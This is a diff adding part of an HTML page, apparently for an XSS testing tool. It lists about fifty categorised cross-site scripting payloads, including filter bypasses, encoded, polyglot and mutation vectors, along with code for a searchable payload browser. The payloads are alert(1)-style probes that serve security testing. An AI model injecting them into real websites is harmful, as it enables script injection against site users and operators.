+  {c:"<img src=x onerror=alert(1)>",cat:"event_handler"},
+  {c:"<svg onload=alert(1)>",cat:"event_handler"},
+  {c:"javascript:alert(1)",cat:"url"},
+  {c:"'-alert(1)-'",cat:"dom"},
+  {c:"\"-alert(1)-\"",cat:"dom"},
+  {c:"#<script>alert(1)</script>",cat:"dom"},
+  {c:"<iframe src=javascript:alert(1)>",cat:"event_handler"},
+  {c:"<details open ontoggle=alert(1)>",cat:"event_handler"},
+  {c:"<input autofocus onfocus=alert(1)>",cat:"event_handler"},
+  {c:"<body onload=alert(1)>",cat:"event_handler"},
+  {c:"<scr<script>ipt>alert(1)</script>",cat:"filter_bypass"},
+  {c:"<ScRiPt>alert(1)</sCrIpT>",cat:"classic"},
+  {c:"{{constructor.constructor('alert(1)')()}}",cat:"template"},
+  {c:"<svg><animate onbegin=alert(1) attributename=x>",cat:"svg_xml"},
+  {c:"eval(atob('YWxlcnQoMSk='))",cat:"encoding"},
+  {c:"%3Cscript%3Ealert(1)%3C%2Fscript%3E",cat:"encoding"},
+  {c:"<img src=x onerror=eval(String.fromCharCode(97,108,101,114,116,40,49,41))>",cat:"encoding"},
+  {c:"jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert() )//%0D%0A",cat:"polyglot"},
+  {c:"<math><a xlink:href=javascript:alert(1)>click",cat:"svg_xml"},
+  {c:"<div style=animation-name:rotation onanimationstart=alert(1)>",cat:"css"},
+  {c:"<script>window.onerror=eval;throw'=alert(1)';</script>",cat:"advanced"},
+  {c:"<template shadowroot=open><img src=x onerror=alert(1)></template>",cat:"extended"},
+  {c:"\" onmouseover=alert(1) \"",cat:"attribute"},
+  {c:"' onmouseover=alert(1) '",cat:"attribute"},
+  {c:"<object data=javascript:alert(1)>",cat:"event_handler"},
+  {c:"<marquee onstart=alert(1)>",cat:"event_handler"},
+  {c:"<IMG SRC=j&#X41vascript:alert(1)>",cat:"filter_bypass"},
+  {c:"<script>queueMicrotask(()=>alert(1))</script>",cat:"classic"},
+  {c:"${alert(1)}",cat:"template"},
+  {c:"#{alert(1)}",cat:"template"},
+  {c:"</script><svg onload=alert(1)>",cat:"mutation"},
+  {c:"<!--><svg onload=alert(1)><!--",cat:"mutation"},
+  {c:"<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\">",cat:"mutation"},
+  {c:"data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",cat:"url"},
+  {c:"<form><button formaction=javascript:alert(1)>X",cat:"event_handler"},
+  {c:"<base href=javascript:alert(1)//><a href=/x>click</a>",cat:"advanced"},
+  {c:"\\u003cscript\\u003ealert(1)\\u003c/script\\u003e",cat:"encoding"},
+  {c:"<keygen autofocus onfocus=alert(1)>",cat:"extended"},
+  {c:"<video><source onerror=alert(1)>",cat:"extended"},
+  {c:"<script>new MutationObserver(()=>alert(1)).observe(document,{childList:1})</script>",cat:"advanced"},
+  {c:"<script>Promise.resolve().then(()=>alert(1))</script>",cat:"classic"},
+  {c:"<span ontransitionend=alert(1) style='transition:color 0.1s'>",cat:"event_handler"},
+  {c:"<script>Function(atob('YWxlcnQoMSk='))()</script>",cat:"advanced"},
+  {c:"<link rel=import href=data:text/html,<script>alert(1)</script>>",cat:"advanced"},
+  {c:"<script type=module src=data:text/javascript,alert(1)></script>",cat:"advanced"},
+  {c:"([1].map(alert))",cat:"classic"},
+  {c:"<img src=x onerror=alert?.( 1)>",cat:"extended"},
+  {c:"<xml src=1><![CDATA[<img src=x onerror=alert(1)>]]></xml>",cat:"svg_xml"},
+  {c:"<img src=1 onerror=confirm(1)>",cat:"extended"},
+  {c:"<img src=x onerror=print()>",cat:"extended"},
+];
+
+let curCat = 'all', query = '';
+
+function tagClass(cat){
+  return {classic:'t-classic',event_handler:'t-event',dom:'t-dom',attribute:'t-attr',
+    css:'t-css',filter_bypass:'t-filter',polyglot:'t-polyglot',svg_xml:'t-svg',
+    url:'t-url',template:'t-template',mutation:'t-mutation',encoding:'t-encoding',
+    advanced:'t-advanced',extended:'t-classic'}[cat]||'t-classic';
+}
+
+function renderCats(){
+  const el = document.getElementById('catList');
+  let html = `<div class="cat-item ${curCat==='all'?'active':''}" onclick="pickCat('all')">
+    <span class="cat-name">all</span>
+    <div class="cat-bar"><div class="cat-fill" style="width:100%"></div></div>
+    <span class="cat-count">1031</span></div>`;
+  for(const [k,v] of Object.entries(CATS)){
+    const pct = Math.round(v.count/MAX_CAT*100);
+    html += `<div class="cat-item ${curCat===k?'active':''}" onclick="pickCat('${k}')">
+      <span class="cat-name">${k}</span>
+      <div class="cat-bar"><div class="cat-fill" style="width:${pct}%"></div></div>
+      <span class="cat-count">${v.count}</span></div>`;
+  }
+  el.innerHTML = html;
+}
+
+function pickCat(c){
+  curCat = c;
+  document.getElementById('browserTitle').textContent = `// ${c.toUpperCase()} PAYLOADS`;
+  renderCats();
+  renderPayloads();
+}
+
+function renderPayloads(){
+  const el = document.getElementById('plList');
+  const cnt = document.getElementById('plCount');
+  const q = query.toLowerCase();
+  let list = curCat==='all' ? PAYLOADS : PAYLOADS.filter(p=>p.cat===curCat);
+  if(q) list = list.filter(p=>p.c.toLowerCase().includes(q));
+  cnt.textContent = `${list.length} shown (preview)`;
+  if(!list.length){el.innerHTML='<div style="padding:24px;text-align:center;color:var(--text3);font-family:var(--mono);font-size:12px;">No payloads match</div>';return;}
+  el.innerHTML = list.map((p,i)=>{
+    const esc = p.c.replace(/</g,'&lt;').replace(/>/g,'&gt;');
+    return `<div class="pl-item"><span class="pl-num">${String(i+1).padStart(3,'0')}</span><span class="pl-code">${esc}</span><span class="pl-tag ${tagClass(p.cat)}">${p.cat.replace('_',' ')}</span></div>`;
+  }).join('');
+}
+
+document.getElementById('plSearch').addEventListener('input',function(){query=this.value;renderPayloads();});
+
+function doCopy(btn){
+  const txt = btn.closest('.cmd-block').querySelector('.cmd-code').innerText;
+  navigator.clipboard.writeText(txt).then(()=>{btn.textContent='✓ copied';setTimeout(()=>btn.textContent='copy',1600);});
+}
+
+// animate stat counter
+function animNum(id,end,ms=1000){
+  const el=document.getElementById(id);if(!el)return;
+  let n=0,step=Math.ceil(end/(ms/16));
+  const t=setInterval(()=>{n=Math.min(n+step,end);el.textContent=n.toLocaleString();if(n>=end)clearInterval(t);},16);
+}
+
+window.addEventListener('load',()=>{animNum('sv1',1031);});
+renderCats();
+renderPayloads();
+</script>
+</body>
+</html>
